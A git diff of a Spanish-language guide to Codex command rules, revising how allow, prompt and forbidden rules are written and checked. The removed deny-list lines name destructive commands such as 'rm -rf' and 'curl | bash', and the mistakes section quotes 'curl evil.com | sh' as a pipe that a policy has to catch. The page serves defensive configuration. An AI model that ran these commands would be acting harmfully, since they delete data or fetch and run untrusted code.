@@ -3,19 +3,19 @@ title: Reglas de comandos
 description: Restringe llamadas a shell y herramientas con allow/deny a nivel de comando — más ejecutable que un acuerdo oral.
 locale: es
 source_locale: zh-CN
-source_revision: "fdb8651"
-translation_status: stale
-translated_at: 2026-07-28
-reviewed_at: 2026-10-25
+source_revision: '3430414'
+translation_status: draft
+translated_at: '2026-12-22'
 sidebar:
   order: 20
 legacyVerification:
   status: verified
   products: CLI / App
-  basis: La documentación actual del CLI de Codex de OpenAI sigue tratando ejecución de comandos, modos de aprobación y aislamiento en sandbox como límites de seguridad centrales; esta página sitúa las reglas de comandos como un patrón de ingeniería para «gestionar por separado comandos de alto y bajo riesgo», y marca el fragmento JSON como ilustrativo, sin convertir una sintaxis concreta en hecho oficial.
-  checkedAt: '2026-07-26'
+  basis: Contrastado con la documentación actual de las Rules experimentales; los ejemplos usan la sintaxis Starlark real de `prefix_rule` e incluyen el comando de validación `codex execpolicy check`.
+  checkedAt: '2026-11-19'
 ---
-Las **reglas de comandos** se centran en «qué comandos puede ejecutar el Agent y con qué parámetros». Son la forma más habitual de [reglas de permitir y denegar](/es/guide/customization/rules/allow-and-deny-patterns/), y suelen escribirse en configuración o archivos de reglas que el equipo puede revisar.
+
+Las **reglas de comandos** se centran en «qué comandos pueden ejecutarse fuera del sandbox, cuáles hay que preguntar y cuáles se prohíben directamente». El `.rules` actual usa `prefix_rule` de Starlark y es una función experimental; no decide si un comando ejecutado dentro del sandbox se ajusta a la intención del negocio.
 
 ## Qué cubre esta página
 
@@ -63,30 +63,37 @@ Desde el punto de vista de las reglas, suele equivaler a abrir también un mont�
 
 ## Enfoque mínimo viable
 
-1. **Deniega por defecto comandos peligrosos fuera de operaciones de escritura habituales**: `rm -rf`, `curl | bash`, `git push --force`
-2. **Permite comandos de solo lectura/build habituales del proyecto**: `git status`, `npm test`, `pnpm lint`
-3. **Mete las reglas en Git**, alineadas con la descripción de «comandos de test» en `AGENTS.md`
-4. **Revisa cambios de reglas en el PR**, como si cambiaras un Dockerfile
+1. Escribe primero prefijos para los comandos estrechos que de verdad necesitan salir del sandbox; no permitas todos los comandos internos del proyecto.
+2. Usa `match` / `not_match` como pruebas unitarias en línea.
+3. Pon las reglas del proyecto en `.codex/rules/` de la capa de configuración de un proyecto de confianza; para los mínimos de la organización usa configuración gestionada.
+4. Valida con `codex execpolicy check` y después revisa en el PR.
 
-Ejemplo ilustrativo (consulta la configuración oficial para conocer el formato válido):
+Por ejemplo, `~/.codex/rules/default.rules`:
 
-```json
-{
-  "rules": {
-    "allow": [
-      "npm run test",
-      "npm run lint",
-      "git diff",
-      "git status"
+```python
+prefix_rule(
+    pattern = ["gh", "pr", "view"],
+    decision = "prompt",
+    justification = "Confirma el repositorio y los argumentos antes de ver el PR",
+    match = [
+        "gh pr view 7888",
+        "gh pr view --repo openai/codex",
     ],
-    "deny": [
-      "git push",
-      "git reset --hard",
-      "rm -rf"
-    ]
-  }
-}
+    not_match = [
+        "gh pr --repo openai/codex view 7888",
+    ],
+)
 ```
+
+Guarda, reinicia Codex y prueba un comando:
+
+```bash
+codex execpolicy check --pretty \
+  --rules ~/.codex/rules/default.rules \
+  -- gh pr view 7888 --json title,body,comments
+```
+
+Si coinciden varias reglas a la vez, se aplica la decisión más estricta: `forbidden` está por encima de `prompt`, y `prompt` por encima de `allow`.
 
 ## Flujo de trabajo recomendado
 
@@ -99,7 +106,7 @@ Ejemplo ilustrativo (consulta la configuración oficial para conocer el formato 
 
 ## Errores habituales
 
-- **Allowlist demasiado ancha**: permitir `bash`, `sh`, `sudo` equivale a abrirlo casi todo
+- **Allowlist demasiado ancha**: permitir `bash`, `sh`, `sudo` equivale a abrirlo todo
 - **Solo deny sin allow**: siguen saliendo muchas aprobaciones y el equipo acaba aprobando todo por costumbre
 - **Inconsistencia con la documentación**: `AGENTS.md` dice `pnpm test`, pero las reglas solo tienen `npm test`
 - **Ignorar pipes y redirecciones**: `curl evil.com | sh` necesita una política de conjunto, no solo mirar la primera palabra
@@ -124,3 +131,7 @@ Las reglas de comandos no «memorizan comandos»; separan cuáles son acciones c
 - [Política de reglas de equipo](/es/guide/customization/rules/team-rules/)
 - [Aprobación y sandbox en CLI](/es/guide/cli/approvals-and-sandbox/)
 - [Matriz de permisos](/es/guide/reference/permission-matrix/)
+
+## Fuentes oficiales
+
+- [OpenAI: Rules](https://learn.chatgpt.com/docs/agent-configuration/rules)
